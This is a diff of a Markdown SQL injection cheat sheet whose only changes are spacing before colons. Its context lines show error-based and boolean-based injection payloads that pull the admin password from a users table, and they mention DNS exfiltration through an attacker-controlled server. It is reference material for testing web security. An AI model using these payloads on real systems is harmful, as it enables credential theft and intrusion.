@@ -119,7 +119,7 @@ value', rank = 'admin
 
 ### Error-Based Leakage
 
-Trigger an error that leaks the queried value:
+Trigger an error that leaks the queried value :
 
 ```sql
 ' union select 'foo' where 1 = (select password from users where username = 'admin' limit 1), null--
@@ -131,7 +131,7 @@ Trigger an error that leaks the queried value:
 
 ### Out-of-Band (DNS Exfiltration)
 
-Requires an attacker-controlled DNS server logging `*.domain.com`:
+Requires an attacker-controlled DNS server logging `*.domain.com` :
 
 ```sql
 -- Oracle example (test, then exfiltrate via subdomain)
@@ -151,7 +151,7 @@ Use single-cell queries to infer data one character at a time.
 
 ### Boolean-Based (Logic)
 
-Compare characters using `substring` / `substr` (note: `<` and `>` follow ASCII order, so digits are `< 'm'`):
+Compare characters using `substring` / `substr` (note: `<` and `>` follow ASCII order, so digits are `< 'm'`) :
 
 ```sql
 ' and (select substring(password, 1, 1) from users where username = 'admin') = 'a'--
